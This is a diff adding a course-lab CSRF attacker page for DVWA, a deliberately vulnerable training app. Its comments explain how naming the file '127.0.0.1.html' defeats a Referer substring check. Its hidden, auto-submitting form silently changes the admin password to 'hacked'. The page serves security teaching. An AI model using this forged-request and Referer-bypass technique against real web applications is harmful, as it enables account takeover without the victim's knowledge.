@@ -1,0 +1,53 @@
+<!--
+  SPTI Lab 14 — CSRF attacker page (medium difficulty bypass)
+
+  How it works:
+    DVWA medium-level CSRF page checks that $_SERVER['HTTP_REFERER']
+    contains $_SERVER['SERVER_NAME'] (i.e. the literal string "127.0.0.1")
+    using eregi(). The check is satisfied if the referrer URL contains
+    that substring anywhere — including the *filename*.
+
+    By saving this file as "127.0.0.1.html" and serving it from any
+    location, the browser sends a Referer header like
+        Referer: http://attacker.tld/127.0.0.1.html
+    which contains "127.0.0.1" and therefore passes the check.
+
+  How to use:
+    1) Save this file as 127.0.0.1.html on a directory served by Apache
+       (e.g. /var/www/html/ on Kali, accessible at http://localhost/127.0.0.1.html
+       — note: serving it from the same host is fine, the demo is the bypass).
+    2) Log in to DVWA as admin.
+    3) In the same browser, open http://localhost/127.0.0.1.html
+    4) The form auto-submits; the admin password is silently changed to "hacked".
+    5) Log out, log back in with admin / hacked to confirm.
+-->
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8">
+    <title>SPTI Lab 14 — CSRF demo</title>
+  </head>
+  <body>
+    <h1>Loading…</h1>
+    <p>If you are seeing this for more than a second, the auto-submit failed —
+       click the button below.</p>
+    <!--
+      DVWA's medium CSRF endpoint expects three GET parameters:
+        password_new, password_conf, Change=Change
+      We embed them in a GET form so the browser issues exactly that request,
+      with the session cookie attached automatically (HttpOnly does not block
+      cookie *sending*; it only blocks JavaScript reads).
+    -->
+    <form id="csrf"
+          action="http://127.0.0.1/DVWA/vulnerabilities/csrf/"
+          method="GET">
+      <input type="hidden" name="password_new"  value="hacked">
+      <input type="hidden" name="password_conf" value="hacked">
+      <input type="hidden" name="Change"        value="Change">
+      <noscript>
+        <button type="submit">Click to continue</button>
+      </noscript>
+    </form>
+    <script>document.getElementById('csrf').submit();</script>
+  </body>
+</html>
